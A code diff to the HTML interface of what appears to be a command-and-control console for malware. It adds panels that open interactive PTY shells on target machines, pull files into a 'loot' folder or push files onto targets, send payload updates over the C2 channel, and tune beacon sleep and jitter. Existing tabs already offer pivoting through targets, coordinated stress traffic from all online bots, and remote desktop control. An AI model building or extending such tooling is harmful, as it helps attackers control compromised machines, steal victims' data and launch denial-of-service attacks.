@@ -83,6 +83,9 @@
       <button data-tab="pivot" title="把目标机当跳板：本机起 SOCKS5，流量经目标机转发">跳板</button>
       <button data-tab="stress" title="让所有在线机器同时向同一个目标发起压测流量">压测</button>
       <button data-tab="desk" title="低帧率实时画面与远程鼠标键盘输入">桌面</button>
+      <button data-tab="pty" title="F4 交互式 PTY 终端（REST/WS）">PTY</button>
+      <button data-tab="xfer" title="F5 gzip/分块/CRC32 传输">传输</button>
+      <button data-tab="ops" title="F1 热更新 / F7 画像 / F9 热配置">运维</button>
     </div>
 
     <!-- ---------- 终端 ---------- -->
@@ -126,6 +129,38 @@
         <input id="dk-text" placeholder="Unicode 文本输入：输入内容后按 Enter 发送（中文/表情均可）" autocomplete="off">
       </div>
       <div class="hint" style="padding:6px 2px">点击画面后可用键盘方向键/修饰键；鼠标移动、左/右/中键、滚轮实时注入。仅 TCP/relay 且 cap 含 desktop 的 C# 载荷可用。</div>
+    </div>
+
+    <!-- ---------- F4 PTY ---------- -->
+    <div class="pane" id="p-pty">
+      <div class="bar" style="gap:6px;flex-wrap:wrap">
+        <select id="pty-shell"><option value="cmd">cmd</option><option value="powershell">PowerShell</option><option value="pwsh">pwsh</option><option value="bash">bash</option></select>
+        <button class="sm primary" id="pty-open">打开 PTY</button><button class="sm" id="pty-close">关闭</button>
+      </div>
+      <pre id="pty-out" style="height:360px;overflow:auto;background:#050b0b;border:1px solid #1d3030;padding:8px;white-space:pre-wrap"></pre>
+      <div class="bar"><input id="pty-input" placeholder="输入命令后 Enter（经 /api/term/input base64）" autocomplete="off"><button class="sm primary" id="pty-send">发送</button></div>
+    </div>
+    <!-- ---------- F5 xfer ---------- -->
+    <div class="pane" id="p-xfer">
+      <div class="hint" style="padding:8px 2px">GET 下载目标文件到 loot；PUT 上传 loot 根目录中的文件到目标机。支持 gzip 逐块压缩、CRC32、ack 与连接级续传。</div>
+      <div class="row"><label>目标/远端路径</label><input id="xfer-rpath" placeholder="如 C:\\temp\\a.bin 或 /tmp/a.bin"></div>
+      <div class="row"><label>本地 loot 文件名 / 保存名</label><input id="xfer-lname" placeholder="GET 可填保存名；PUT 填 loot 根目录已有文件名"></div>
+      <div class="row"><label>压缩</label><select id="xfer-enc"><option value="gzip">gzip（不可压缩块自动 raw）</option><option value="raw">raw</option></select></div>
+      <div class="bar"><button class="sm primary" id="xfer-get-btn">GET 下载到 loot</button><button class="sm primary" id="xfer-put-btn">PUT 上传到目标</button></div>
+      <pre id="xfer-get-st" class="hint"></pre><pre id="xfer-put-st" class="hint"></pre>
+    </div>
+    <!-- ---------- F1/F7/F9 Ops ---------- -->
+    <div class="pane" id="p-ops">
+      <div class="hint" style="padding:6px 2px">F1 热更新</div>
+      <div class="row"><label>payload_name</label><input id="ops-payload" placeholder="payloads 目录中的新包文件名，如 yj_v2.exe"></div>
+      <div class="row"><label>url_base（可空）</label><input id="ops-url" placeholder="OOB 可留空使用服务端默认；inband 无需填写"></div>
+      <label class="chk"><input type="checkbox" id="ops-inband"> inband update_chunk（走当前 C2 通道）</label>
+      <div class="bar"><button class="sm primary" id="ops-upd-btn">下发更新</button></div><pre id="ops-upd-st" class="hint"></pre>
+      <div class="hint" style="padding:6px 2px">F9 热配置 / F7 环境画像</div>
+      <div class="row"><label>sleep</label><input id="ops-sleep" type="number" value="5"><label>jitter</label><input id="ops-jitter" type="number" value="20"></div>
+      <div class="bar"><button class="sm" id="ops-cfg-load">读取配置</button><button class="sm primary" id="ops-cfg-apply">应用配置</button><button class="sm" id="ops-profile-btn">查看画像/建议</button></div>
+      <pre id="ops-cfg-st" class="hint" style="max-height:120px;overflow:auto"></pre>
+      <pre id="ops-profile-out" class="hint" style="max-height:180px;overflow:auto"></pre>
     </div>
 
     <!-- ---------- 文件 ---------- -->
@@ -656,6 +691,7 @@
 <script src="/console-files.js"></script>
 <script src="/console-build.js"></script>
 <script src="/console-desk.js"></script>
+<script src="/console-ops.js"></script>
 <script src="/console-boot.js"></script>
 </body>
 </html>
